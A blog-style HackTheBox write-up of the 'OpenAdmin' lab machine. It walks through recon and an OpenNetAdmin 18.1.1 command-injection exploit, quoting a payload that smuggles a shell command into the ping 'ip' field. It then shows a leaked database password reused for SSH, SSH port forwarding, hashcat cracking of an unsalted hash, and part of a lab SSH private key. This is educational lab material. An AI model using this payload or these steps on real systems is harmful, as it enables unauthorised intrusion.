@@ -1,0 +1,868 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/openadmin.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] OpenAdmin - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>OpenAdmin</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">OpenAdmin</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">opennetadmin 18.1.1 rce (xajax ping command injection)</span>
+                    <span class="tag">database_settings.inc.php credential leak + reuse</span>
+                    <span class="tag">internal vhost via ssh local port forward</span>
+                    <span class="tag">unsalted sha-512 cracking</span>
+                    <span class="tag">encrypted ssh key cracking (ssh2john)</span>
+                    <span class="tag">sudo nano (gtfobins)</span>
+                </div>
+
+                <img src="../../images/hackthebox/openadmin/index.png" alt="OpenAdmin Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. Only two ports are open: SSH on 22 and Apache on 80, which serves the stock Ubuntu "It works" page.</p>
+
+                <pre><code>[OpenAdmin] cat nmap
+# Nmap 7.94SVN scan initiated Tue Oct 27 11:21:01 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.88.124
+Warning: 10.129.88.124 giving up on port because retransmission cap hit (2).
+Nmap scan report for 10.129.88.124
+Host is up (0.15s latency).
+Not shown: 64204 closed tcp ports (reset), 1329 filtered tcp ports (no-response)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   2048 4b:98:df:85:d1:7e:f0:3d:da:48:cd:bc:92:00:b7:54 (RSA)
+|   256 dc:eb:3d:c9:44:d1:18:b1:22:b4:cf:de:bd:6c:7a:54 (ECDSA)
+|_  256 dc:ad:ca:3c:11:31:5b:6f:e6:a4:89:34:7c:9b:e5:50 (ED25519)
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+| http-methods:
+|_  Supported Methods: HEAD GET POST OPTIONS
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+|_http-title: Apache2 Ubuntu Default Page: It works
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Tue Oct 27 11:21:50 2026 -- 1 IP address (1 host up) scanned in 49.38 seconds</code></pre>
+
+                <p>A default page usually means the real content lives in subdirectories, so I fuzz for directories:</p>
+
+                <pre><code>[OpenAdmin] ffuf -u 'http://10.129.88.124/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt -fs 275,278
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://10.129.88.124/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response size: 275,278
+________________________________________________
+
+music                   [Status: 301, Size: 314, Words: 20, Lines: 10, Duration: 147ms]
+artwork                 [Status: 301, Size: 316, Words: 20, Lines: 10, Duration: 148ms]
+sierra                  [Status: 301, Size: 315, Words: 20, Lines: 10, Duration: 153ms]</code></pre>
+
+                <p>The interesting one is <code>/music</code>: its <strong>Login</strong> button points to <code>http://10.129.88.124/ona/</code>.</p>
+
+                <p><code>/ona/</code> is <strong>OpenNetAdmin</strong>, an open source IP address management (IPAM) and network inventory web application written in PHP. It tracks subnets, hosts and DNS records, and it ships with tooling to ping and scan the hosts it manages. The page discloses the version: <strong>v18.1.1</strong>.</p>
+
+                <h2>Exploitation</h2>
+
+                <h3>OpenNetAdmin 18.1.1 command injection</h3>
+
+                <p>OpenNetAdmin 18.1.1 has an unauthenticated remote code execution bug, described in <a href="https://medium.com/r3d-buck3t/remote-code-execution-in-opennetadmin-5d5a53b1e67">this write-up</a> and in more detail by <a href="https://zacheller.dev/open-net-admin">zacheller</a>. The frontend talks to the backend through <strong>xajax</strong>, a PHP library that lets JavaScript call server-side PHP functions by POSTing the function name in <code>xajax</code> and its arguments in <code>xajaxargs[]</code>. The exposed <code>window_submit</code> function loads a window module and calls a function inside it, passing a form string of <code>key=&gt;value</code> pairs.</p>
+
+                <p>Asking for the <code>tooltips</code> module and its <code>ping</code> function lands in <code>ws_ping()</code> in <code>tooltips.inc.php</code>, which builds a shell command straight from the parsed form:</p>
+
+                <pre><code>$output = shell_exec("ping -n -w 3 -c 3 {$form['ip']}");</code></pre>
+
+                <p>The <code>ip</code> value is never validated or escaped, so a value that starts with <code>;</code> ends the <code>ping</code> command and appends my own. The request needs no session cookie, so it works unauthenticated. I used amriunix's <a href="https://github.com/amriunix/ona-rce/blob/master/ona-rce.py">ona-rce</a>, whose payload is exactly that request, with the command wrapped between <code>BEGIN</code>/<code>END</code> markers to cut its output out of the response:</p>
+
+                <pre><code>payload = {
+    'xajax':'window_submit',
+    'xajaxr':'1574117726710',
+    'xajaxargs[]':['tooltips','ip=&gt;;echo \"BEGIN\";{} 2&gt;&amp;1;echo \"END\"'.format(cmd),'ping']
+}</code></pre>
+
+                <pre><code>[OpenAdmin] python3 exploit.py exploit http://10.129.88.124/ona/
+[*] OpenNetAdmin 18.1.1 - Remote Code Execution
+[+] Connecting !
+[+] Connected Successfully!
+sh$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+sh$</code></pre>
+
+                <p>That is code execution as <code>www-data</code>. Each command runs in a new <code>shell_exec</code>, so there is no working directory or state between commands. I used it to spawn a proper reverse shell and continued from there.</p>
+
+                <h3>www-data to jimmy: database password reuse</h3>
+
+                <p>The application lives in <code>/opt/ona/www</code>. OpenNetAdmin keeps its database credentials in <code>local/config/database_settings.inc.php</code> (a quick search for the 18.1.1 config file location gives the path):</p>
+
+                <pre><code>www-data@openadmin:/opt/ona/www$ cd local/
+config/     nmap_scans/ plugins/
+www-data@openadmin:/opt/ona/www$ cd local/config/
+www-data@openadmin:/opt/ona/www/local/config$ ls -la
+total 16
+drwxrwxr-x 2 www-data www-data 4096 Nov 21  2019 .
+drwxrwxr-x 5 www-data www-data 4096 Jan  3  2018 ..
+-rw-r--r-- 1 www-data www-data  426 Nov 21  2019 database_settings.inc.php
+-rw-rw-r-- 1 www-data www-data 1201 Jan  3  2018 motd.txt.example
+-rw-r--r-- 1 www-data www-data    0 Nov 21  2019 run_installer
+www-data@openadmin:/opt/ona/www/local/config$ cat database_settings.inc.php
+&lt;?php
+
+$ona_contexts=array (
+  'DEFAULT' =&gt;
+  array (
+    'databases' =&gt;
+    array (
+      0 =&gt;
+      array (
+        'db_type' =&gt; 'mysqli',
+        'db_host' =&gt; 'localhost',
+        'db_login' =&gt; 'ona_sys',
+        'db_passwd' =&gt; 'n1nj4W4rri0R!',
+        'db_database' =&gt; 'ona_default',
+        'db_debug' =&gt; false,
+      ),
+    ),
+    'description' =&gt; 'Default data context',
+    'context_color' =&gt; '#D3DBFF',
+  ),
+);
+
+?&gt;www-data@openadmin:/opt/ona/www/local/config$</code></pre>
+
+                <p>Two users have a login shell, <code>jimmy</code> and <code>joanna</code>:</p>
+
+                <pre><code>www-data@openadmin:/opt/ona/www/local/config$ cat /etc/passwd | grep sh
+root:x:0:0:root:/root:/bin/bash
+sshd:x:110:65534::/run/sshd:/usr/sbin/nologin
+jimmy:x:1000:1000:jimmy:/home/jimmy:/bin/bash
+joanna:x:1001:1001:,,,:/home/joanna:/bin/bash</code></pre>
+
+                <p>The database password <code>n1nj4W4rri0R!</code> is reused by <code>jimmy</code> for SSH:</p>
+
+                <pre><code>[OpenAdmin] ssh jimmy@10.129.88.124
+The authenticity of host '10.129.88.124 (10.129.88.124)' can't be established.
+ED25519 key fingerprint is SHA256:wrS/uECrHJqacx68XwnuvI9W+bbKl+rKdSh799gacqo.
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '10.129.88.124' (ED25519) to the list of known hosts.
+jimmy@10.129.88.124's password:
+Welcome to Ubuntu 18.04.3 LTS (GNU/Linux 4.15.0-70-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Tue Oct 27 14:37:13 UTC 2026
+
+  System load:  0.1               Processes:             181
+  Usage of /:   30.9% of 7.81GB   Users logged in:       0
+  Memory usage: 9%                IP address for ens160: 10.129.88.124
+  Swap usage:   0%
+
+
+ * Canonical Livepatch is available for installation.
+   - Reduce system reboots and improve kernel security. Activate at:
+     https://ubuntu.com/livepatch
+
+39 packages can be updated.
+11 updates are security updates.
+
+
+Last login: Thu Jan  2 20:50:03 2020 from 10.10.14.3
+jimmy@openadmin:~$ id
+uid=1000(jimmy) gid=1000(jimmy) groups=1000(jimmy),1002(internal)
+jimmy@openadmin:~$ ls -la
+total 32
+drwxr-x--- 5 jimmy jimmy 4096 Nov 22  2019 .
+drwxr-xr-x 4 root  root  4096 Nov 22  2019 ..
+lrwxrwxrwx 1 jimmy jimmy    9 Nov 21  2019 .bash_history -&gt; /dev/null
+-rw-r--r-- 1 jimmy jimmy  220 Apr  4  2018 .bash_logout
+-rw-r--r-- 1 jimmy jimmy 3771 Apr  4  2018 .bashrc
+drwx------ 2 jimmy jimmy 4096 Nov 21  2019 .cache
+drwx------ 3 jimmy jimmy 4096 Nov 21  2019 .gnupg
+drwxrwxr-x 3 jimmy jimmy 4096 Nov 22  2019 .local
+-rw-r--r-- 1 jimmy jimmy  807 Apr  4  2018 .profile
+jimmy@openadmin:~$</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>jimmy to joanna: the internal site</h3>
+
+                <p><code>jimmy</code> has no <code>sudo</code> rights, the SUID list is stock, and <code>/opt/priv</code> is an empty root-owned file (it comes back later):</p>
+
+                <pre><code>jimmy@openadmin:~$ ls -la /opt/
+total 12
+drwxr-xr-x  3 root     root     4096 Jan  4  2020 .
+drwxr-xr-x 24 root     root     4096 Aug 17  2021 ..
+drwxr-x---  7 www-data www-data 4096 Nov 21  2019 ona
+-rw-r--r--  1 root     root        0 Nov 22  2019 priv
+
+jimmy@openadmin:/opt$ cat priv
+jimmy@openadmin:/opt$ ls -la
+total 12
+drwxr-xr-x  3 root     root     4096 Jan  4  2020 .
+drwxr-xr-x 24 root     root     4096 Aug 17  2021 ..
+drwxr-x---  7 www-data www-data 4096 Nov 21  2019 ona
+-rw-r--r--  1 root     root        0 Nov 22  2019 priv
+jimmy@openadmin:/opt$ find / -perm /4000 2&gt;/dev/null
+/usr/lib/openssh/ssh-keysign
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/snapd/snap-confine
+/usr/lib/x86_64-linux-gnu/lxc/lxc-user-nic
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/lib/policykit-1/polkit-agent-helper-1
+/usr/bin/newgrp
+/usr/bin/pkexec
+/usr/bin/newgidmap
+/usr/bin/sudo
+/usr/bin/passwd
+/usr/bin/newuidmap
+/usr/bin/chsh
+/usr/bin/traceroute6.iputils
+/usr/bin/chfn
+/usr/bin/gpasswd
+/usr/bin/at
+/bin/ping
+/bin/umount
+/bin/su
+/bin/mount
+/bin/fusermount
+/snap/core/7270/bin/mount
+/snap/core/7270/bin/ping
+/snap/core/7270/bin/ping6
+/snap/core/7270/bin/su
+/snap/core/7270/bin/umount
+/snap/core/7270/usr/bin/chfn
+/snap/core/7270/usr/bin/chsh
+/snap/core/7270/usr/bin/gpasswd
+/snap/core/7270/usr/bin/newgrp
+/snap/core/7270/usr/bin/passwd
+/snap/core/7270/usr/bin/sudo
+/snap/core/7270/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/snap/core/7270/usr/lib/openssh/ssh-keysign
+/snap/core/7270/usr/lib/snapd/snap-confine
+/snap/core/7270/usr/sbin/pppd
+/snap/core/8039/bin/mount
+/snap/core/8039/bin/ping
+/snap/core/8039/bin/ping6
+/snap/core/8039/bin/su
+/snap/core/8039/bin/umount
+/snap/core/8039/usr/bin/chfn
+/snap/core/8039/usr/bin/chsh
+/snap/core/8039/usr/bin/gpasswd
+/snap/core/8039/usr/bin/newgrp
+/snap/core/8039/usr/bin/passwd
+/snap/core/8039/usr/bin/sudo
+/snap/core/8039/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/snap/core/8039/usr/lib/openssh/ssh-keysign
+/snap/core/8039/usr/lib/snapd/snap-confine
+/snap/core/8039/usr/sbin/pppd
+jimmy@openadmin:/opt$</code></pre>
+
+                <p>The lead is the group: <code>jimmy</code> is in <code>internal</code>, and so is <code>joanna</code>.</p>
+
+                <pre><code>jimmy@openadmin:~$ groups
+jimmy internal
+jimmy@openadmin:~$ cat /etc/group
+root:x:0:
+daemon:x:1:
+bin:x:2:
+sys:x:3:
+adm:x:4:syslog
+tty:x:5:
+disk:x:6:
+lp:x:7:
+mail:x:8:
+news:x:9:
+uucp:x:10:
+man:x:12:
+proxy:x:13:
+kmem:x:15:
+dialout:x:20:
+fax:x:21:
+voice:x:22:
+cdrom:x:24:
+floppy:x:25:
+tape:x:26:
+sudo:x:27:
+audio:x:29:
+dip:x:30:
+www-data:x:33:
+backup:x:34:
+operator:x:37:
+list:x:38:
+irc:x:39:
+src:x:40:
+gnats:x:41:
+shadow:x:42:
+utmp:x:43:
+video:x:44:
+sasl:x:45:
+plugdev:x:46:
+staff:x:50:
+games:x:60:
+users:x:100:
+nogroup:x:65534:
+systemd-journal:x:101:
+systemd-network:x:102:
+systemd-resolve:x:103:
+input:x:104:
+crontab:x:105:
+syslog:x:106:
+messagebus:x:107:
+lxd:x:108:
+mlocate:x:109:
+uuidd:x:110:
+ssh:x:111:
+landscape:x:112:
+jimmy:x:1000:
+ssl-cert:x:113:
+mysql:x:114:
+joanna:x:1001:
+internal:x:1002:jimmy,joanna
+netdev:x:115:
+jimmy@openadmin:~$</code></pre>
+
+                <pre><code>jimmy@openadmin:~$ find / -group internal 2&gt;/dev/null
+/var/www/internal
+/var/www/internal/main.php
+/var/www/internal/logout.php
+/var/www/internal/index.php</code></pre>
+
+                <p><code>/var/www/internal</code> is a small PHP app owned by <code>jimmy</code> and the <code>internal</code> group:</p>
+
+                <pre><code>jimmy@openadmin:/var/www/internal$ pwd
+/var/www/internal
+jimmy@openadmin:/var/www/internal$ ls -la
+total 20
+drwxrwx--- 2 jimmy internal 4096 Nov 23  2019 .
+drwxr-xr-x 4 root  root     4096 Nov 22  2019 ..
+-rwxrwxr-x 1 jimmy internal 3229 Nov 22  2019 index.php
+-rwxrwxr-x 1 jimmy internal  185 Nov 23  2019 logout.php
+-rwxrwxr-x 1 jimmy internal  339 Nov 23  2019 main.php
+jimmy@openadmin:/var/www/internal$ cat index.php
+&lt;?php
+   ob_start();
+   session_start();
+?&gt;
+
+&lt;?
+   // error_reporting(E_ALL);
+   // ini_set("display_errors", 1);
+?&gt;
+
+&lt;html lang = "en"&gt;
+
+   &lt;head&gt;
+      &lt;title&gt;Tutorialspoint.com&lt;/title&gt;
+      &lt;link href = "css/bootstrap.min.css" rel = "stylesheet"&gt;
+
+      &lt;style&gt;
+         body {
+            padding-top: 40px;
+            padding-bottom: 40px;
+            background-color: #ADABAB;
+         }
+
+         .form-signin {
+            max-width: 330px;
+            padding: 15px;
+            margin: 0 auto;
+            color: #017572;
+         }
+
+         .form-signin .form-signin-heading,
+         .form-signin .checkbox {
+            margin-bottom: 10px;
+         }
+
+         .form-signin .checkbox {
+            font-weight: normal;
+         }
+
+         .form-signin .form-control {
+            position: relative;
+            height: auto;
+            -webkit-box-sizing: border-box;
+            -moz-box-sizing: border-box;
+            box-sizing: border-box;
+            padding: 10px;
+            font-size: 16px;
+         }
+
+         .form-signin .form-control:focus {
+            z-index: 2;
+         }
+
+         .form-signin input[type="email"] {
+            margin-bottom: -1px;
+            border-bottom-right-radius: 0;
+            border-bottom-left-radius: 0;
+            border-color:#017572;
+         }
+
+         .form-signin input[type="password"] {
+            margin-bottom: 10px;
+            border-top-left-radius: 0;
+            border-top-right-radius: 0;
+            border-color:#017572;
+         }
+
+         h2{
+            text-align: center;
+            color: #017572;
+         }
+      &lt;/style&gt;
+
+   &lt;/head&gt;
+   &lt;body&gt;
+
+      &lt;h2&gt;Enter Username and Password&lt;/h2&gt;
+      &lt;div class = "container form-signin"&gt;
+        &lt;h2 class="featurette-heading"&gt;Login Restricted.&lt;span class="text-muted"&gt;&lt;/span&gt;&lt;/h2&gt;
+          &lt;?php
+            $msg = '';
+
+            if (isset($_POST['login']) &amp;&amp; !empty($_POST['username']) &amp;&amp; !empty($_POST['password'])) {
+              if ($_POST['username'] == 'jimmy' &amp;&amp; hash('sha512',$_POST['password']) == '00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1') {
+                  $_SESSION['username'] = 'jimmy';
+                  header("Location: /main.php");
+              } else {
+                  $msg = 'Wrong username or password.';
+              }
+            }
+         ?&gt;
+      &lt;/div&gt; &lt;!-- /container --&gt;
+
+      &lt;div class = "container"&gt;
+
+         &lt;form class = "form-signin" role = "form"
+            action = "&lt;?php echo htmlspecialchars($_SERVER['PHP_SELF']);
+            ?&gt;" method = "post"&gt;
+            &lt;h4 class = "form-signin-heading"&gt;&lt;?php echo $msg; ?&gt;&lt;/h4&gt;
+            &lt;input type = "text" class = "form-control"
+               name = "username"
+               required autofocus&gt;&lt;/br&gt;
+            &lt;input type = "password" class = "form-control"
+               name = "password" required&gt;
+            &lt;button class = "btn btn-lg btn-primary btn-block" type = "submit"
+               name = "login"&gt;Login&lt;/button&gt;
+         &lt;/form&gt;
+
+      &lt;/div&gt;
+
+   &lt;/body&gt;
+&lt;/html&gt;</code></pre>
+
+                <p><code>index.php</code> is a login form that only accepts the username <code>jimmy</code> and compares <code>hash('sha512', $_POST['password'])</code> with a hardcoded hash. On success it sets <code>$_SESSION['username']</code> and redirects to <code>/main.php</code>. And <code>main.php</code>, once logged in, prints <code>joanna</code>'s SSH private key:</p>
+
+                <pre><code>jimmy@openadmin:/var/www/internal$ cat logout.php
+&lt;?php
+   session_start();
+   unset($_SESSION["username"]);
+   unset($_SESSION["password"]);
+
+   echo 'You have cleaned session';
+   header('Refresh: 2; URL = index.php');
+?&gt;
+jimmy@openadmin:/var/www/internal$ cat main.php
+&lt;?php session_start(); if (!isset ($_SESSION['username'])) { header("Location: /index.php"); };
+# Open Admin Trusted
+# OpenAdmin
+$output = shell_exec('cat /home/joanna/.ssh/id_rsa');
+echo "&lt;pre&gt;$output&lt;/pre&gt;";
+?&gt;
+&lt;html&gt;
+&lt;h3&gt;Don't forget your "ninja" password&lt;/h3&gt;
+Click here to logout &lt;a href="logout.php" tite = "Logout"&gt;Session
+&lt;/html&gt;
+jimmy@openadmin:/var/www/internal$</code></pre>
+
+                <p>Reading the source is not enough: the key is only readable by <code>joanna</code>, so the page has to be requested through the web server, which runs this site with the rights to read it. The site is not on port 80. Listing listening sockets shows an extra port bound to localhost:</p>
+
+                <pre><code>jimmy@openadmin:/var/www/internal$ ss -nltp
+State                               Recv-Q                               Send-Q                                                               Local Address:Port                                                                Peer Address:Port
+LISTEN                              0                                    80                                                                       127.0.0.1:3306                                                                     0.0.0.0:*
+LISTEN                              0                                    128                                                                      127.0.0.1:52846                                                                    0.0.0.0:*
+LISTEN                              0                                    128                                                                  127.0.0.53%lo:53                                                                       0.0.0.0:*
+LISTEN                              0                                    128                                                                        0.0.0.0:22                                                                       0.0.0.0:*
+LISTEN                              0                                    128                                                                              *:80                                                                             *:*
+LISTEN                              0                                    128                                                                           [::]:22                                                                          [::]:*</code></pre>
+
+                <p>A <code>curl</code> to <code>127.0.0.1:52846</code> returns the same "Login Restricted" form as <code>index.php</code> (with the PHP already rendered), so that port is the internal site. To use it from my browser and Burp, I forward the port over SSH:</p>
+
+                <pre><code>[OpenAdmin] ssh -L 52846:127.0.0.1:52846 jimmy@10.129.88.124
+jimmy@10.129.88.124's password:
+Welcome to Ubuntu 18.04.3 LTS (GNU/Linux 4.15.0-70-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Tue Oct 27 14:56:16 UTC 2026
+
+  System load:  0.08              Processes:             180
+  Usage of /:   30.9% of 7.81GB   Users logged in:       1
+  Memory usage: 14%               IP address for ens160: 10.129.88.124
+  Swap usage:   0%
+
+
+ * Canonical Livepatch is available for installation.
+   - Reduce system reboots and improve kernel security. Activate at:
+     https://ubuntu.com/livepatch
+
+39 packages can be updated.
+11 updates are security updates.
+
+Failed to connect to https://changelogs.ubuntu.com/meta-release-lts. Check your Internet connection or proxy settings
+
+
+Last login: Tue Oct 27 14:37:14 2026 from 10.10.14.241
+jimmy@openadmin:~$</code></pre>
+
+                <p>From my box, <code>curl -i http://localhost:52846/</code> now returns the same login page and a fresh <code>PHPSESSID</code> cookie. Logging in with <code>jimmy</code>'s SSH password returns <em>"Wrong username or password."</em>:</p>
+
+                <pre><code>POST /index.php HTTP/1.1
+Host: localhost:52846
+Content-Length: 46
+Cache-Control: max-age=0
+sec-ch-ua: "Not A(Brand";v="99", "Chromium";v="154"
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: "Linux"
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36
+Origin: http://localhost:52846
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+Referer: http://localhost:52846/
+Accept-Encoding: gzip, deflate, br
+Cookie: PHPSESSID=cauftthq3bjgt3tnot8qqcc6f6
+Connection: keep-alive
+
+username=jimmy&amp;password=n1nj4W4rri0R%21&amp;login=</code></pre>
+
+                <p>So I need the plaintext behind the hash. It is a single unsalted SHA-512, which costs one hash computation per guess, so a wordlist attack is fast:</p>
+
+                <pre><code>[OpenAdmin] hashcat --identify hash
+The following 8 hash-modes match the structure of your input hash:
+
+      # | Name                                                       | Category
+  ======+============================================================+======================================
+   1700 | SHA2-512                                                   | Raw Hash
+  17600 | SHA3-512                                                   | Raw Hash
+  11800 | GOST R 34.11-2012 (Streebog) 512-bit, big-endian           | Raw Hash
+  18000 | Keccak-512                                                 | Raw Hash
+   6100 | Whirlpool                                                  | Raw Hash
+   1770 | sha512(utf16le($pass))                                     | Raw Hash
+   5720 | Cisco-ISE Hashed Password (SHA256)                         | Operating System
+  21000 | BitShares v0.x - sha512(sha512_bin(pass))                  | Cryptocurrency Wallet</code></pre>
+
+                <pre><code>[OpenAdmin] hashcat -m 1700 hash /usr/share/wordlists/SecLists/Passwords/*
+
+Dictionary cache hit:
+* Filename..: /usr/share/wordlists/SecLists/Passwords/Wikipedia/wikipedia_de_vowels_no_compounds_top-1000000.txt
+* Passwords.: 1000000
+* Bytes.....: 11344805
+* Keyspace..: 1000000
+
+00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1:Revealed
+
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 1700 (SHA2-512)
+Hash.Target......: 00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc65880...0523b1
+Time.Started.....: Tue Oct 27 12:01:11 2026 (0 secs)
+Time.Estimated...: Tue Oct 27 12:01:11 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/usr/share/wordlists/SecLists/Passwords/Wikipedia/wikipedia_de_vowels_no_compounds_top-1000000.txt)
+Guess.Queue......: 159/164 (96.95%)
+Speed.#01........:  9678.8 kH/s (0.56ms) @ Accel:1024 Loops:1 Thr:1 Vec:4
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 24576/1000000 (2.46%)
+Rejected.........: 0/24576 (0.00%)
+Restore.Point....: 12288/1000000 (1.23%)
+Restore.Sub.#01..: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidate.Engine.: Device Generator
+Candidates.#01...: Karrierestationen -&gt; unnötige
+Hardware.Mon.#01.: Temp: 86c Util: 37%
+
+Started: Tue Oct 27 12:01:00 2026
+Stopped: Tue Oct 27 12:01:12 2026</code></pre>
+
+                <p>Logging in as <code>jimmy:Revealed</code> sets the session and redirects to <code>/main.php</code>:</p>
+
+                <pre><code>POST /index.php HTTP/1.1
+Host: localhost:52846
+Content-Length: 39
+Cache-Control: max-age=0
+sec-ch-ua: "Not A(Brand";v="99", "Chromium";v="154"
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: "Linux"
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36
+Origin: http://localhost:52846
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+Referer: http://localhost:52846/index.php
+Accept-Encoding: gzip, deflate, br
+Cookie: PHPSESSID=cauftthq3bjgt3tnot8qqcc6f6
+Connection: keep-alive
+
+username=jimmy&amp;password=Revealed&amp;login=
+
+HTTP/1.1 302 Found
+Date: Tue, 27 Oct 2026 15:03:16 GMT
+Server: Apache/2.4.29 (Ubuntu)
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Location: /main.php
+Content-Length: 2519
+Keep-Alive: timeout=5, max=100
+Connection: Keep-Alive
+Content-Type: text/html; charset=UTF-8</code></pre>
+
+                <pre><code>GET /main.php HTTP/1.1
+Host: localhost:52846
+Cache-Control: max-age=0
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+sec-ch-ua: "Not A(Brand";v="99", "Chromium";v="154"
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: "Linux"
+Referer: http://localhost:52846/index.php
+Accept-Encoding: gzip, deflate, br
+Cookie: PHPSESSID=cauftthq3bjgt3tnot8qqcc6f6
+Connection: keep-alive
+
+
+HTTP/1.1 200 OK
+Date: Tue, 27 Oct 2026 15:03:16 GMT
+Server: Apache/2.4.29 (Ubuntu)
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Vary: Accept-Encoding
+Content-Length: 1902
+Keep-Alive: timeout=5, max=99
+Connection: Keep-Alive
+Content-Type: text/html; charset=UTF-8
+
+&lt;pre&gt;-----BEGIN RSA PRIVATE KEY-----
+Proc-Type: 4,ENCRYPTED
+DEK-Info: AES-128-CBC,2AF25344B8391A25A9B318F3FD767D6D
+
+kG0UYIcGyaxupjQqaS2e1HqbhwRLlNctW2HfJeaKUjWZH4usiD9AtTnIKVUOpZN8
+ad/StMWJ+MkQ5MnAMJglQeUbRxcBP6++Hh251jMcg8ygYcx1UMD03ZjaRuwcf0YO
+ShNbbx8Euvr2agjbF+ytimDyWhoJXU+UpTD58L+SIsZzal9U8f+Txhgq9K2KQHBE
